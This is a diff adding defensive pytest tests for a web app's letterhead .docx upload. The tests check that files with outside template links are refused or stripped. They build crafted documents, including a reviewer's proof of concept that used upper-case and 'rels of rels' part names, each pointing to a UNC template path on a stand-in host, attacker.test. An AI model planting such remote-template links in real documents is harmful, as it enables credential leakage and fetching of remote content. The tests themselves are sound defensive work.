@@ -717,3 +717,87 @@ async def test_letterhead_outside_template_link_is_stripped(
     assert [(row.action, row.data) for row in rows] == [
         ("settings.letterhead_set", {"size_bytes": len(stored)})
     ]
+
+
+# The reviewer's proof of concept: an upper-case settings rels part (so the exact-case source
+# lookup missed word/settings.xml) plus a "rels of a rels" part that restored the outside link.
+UNC_TEMPLATE = _external(ATTACHED_TEMPLATE, r"\\attacker.test\s\t.dotx", "rId1")
+POC = docx(
+    extra={
+        "word/settings.xml": SETTINGS_XML.encode(),
+        "word/_rels/SETTINGS.XML.RELS": _rels(UNC_TEMPLATE),
+        "word/_rels/_rels/SETTINGS.XML.RELS.rels": _rels(UNC_TEMPLATE),
+    }
+)
+
+
+@pytest.mark.parametrize(
+    "data",
+    [
+        POC,
+        # A relationships part for a relationships part is refused on its own.
+        docx(extra={"word/_rels/_rels/document.xml.rels.rels": _rels(STYLES_REL)}),
+        # Two entries whose names differ only in case.
+        docx(extra={"word/header1.xml": b"<w:hdr/>", "word/HEADER1.xml": b"<w:hdr/>"}),
+        docx(extra={"Word/Document.xml": b"<w:document/>"}),
+    ],
+    ids=["reviewer-poc", "rels-of-rels", "case-duplicate", "case-duplicate-main"],
+)
+async def test_letterhead_refuses_part_name_tricks(
+    client: httpx.AsyncClient,
+    tenant: uuid.UUID,
+    owner_engine: AsyncEngine,
+    store: ObjectStore,
+    data: bytes,
+) -> None:
+    r = await put_letterhead(client, tenant, data)
+    assert (r.status_code, r.json()["code"]) == (422, "unsafe_content")
+    assert await store.keys(f"tenants/{tenant}/") == []
+    assert await audit_rows(owner_engine, tenant) == []
+
+
+async def test_letterhead_template_link_stripped_whatever_the_part_name_case(
+    client: httpx.AsyncClient, tenant: uuid.UUID, store: ObjectStore
+) -> None:
+    data = docx(
+        extra={
+            "word/settings.xml": SETTINGS_XML.encode(),
+            "word/_rels/SETTINGS.XML.RELS": _rels(UNC_TEMPLATE, STYLES_REL.replace("1", "2")),
+        }
+    )
+    r = await put_letterhead(client, tenant, data)
+    assert r.status_code == 200, r.text
+    stored = await store.get(f"tenants/{tenant}/letterhead.docx")
+    assert stored is not None
+    with zipfile.ZipFile(io.BytesIO(stored)) as archive:
+        assert "attachedTemplate" not in archive.read("word/settings.xml").decode()
+        assert b"External" not in archive.read("word/_rels/SETTINGS.XML.RELS")
+
+
+@pytest.mark.parametrize(
+    "broken", ["_strip_templates", "_without_relationships", "_without_template_elements"]
+)
+async def test_stripped_letterhead_is_checked_again(
+    client: httpx.AsyncClient,
+    tenant: uuid.UUID,
+    store: ObjectStore,
+    monkeypatch: pytest.MonkeyPatch,
+    broken: str,
+) -> None:
+    # Should a later change break the removal, the check of the rewritten file still refuses
+    # it: no outside template link and no reference to a removed link may be stored.
+    from app.tenants import settings as settings_module
+
+    if broken == "_strip_templates":
+        monkeypatch.setattr(settings_module, broken, lambda data, templates: data)
+    else:
+        monkeypatch.setattr(settings_module, broken, lambda part, ids: part)
+    data = docx(
+        extra={
+            "word/settings.xml": SETTINGS_XML.encode(),
+            "word/_rels/settings.xml.rels": _rels(UNC_TEMPLATE),
+        }
+    )
+    r = await put_letterhead(client, tenant, data)
+    assert (r.status_code, r.json()["code"]) == (422, "unsafe_content")
+    assert await store.keys(f"tenants/{tenant}/") == []
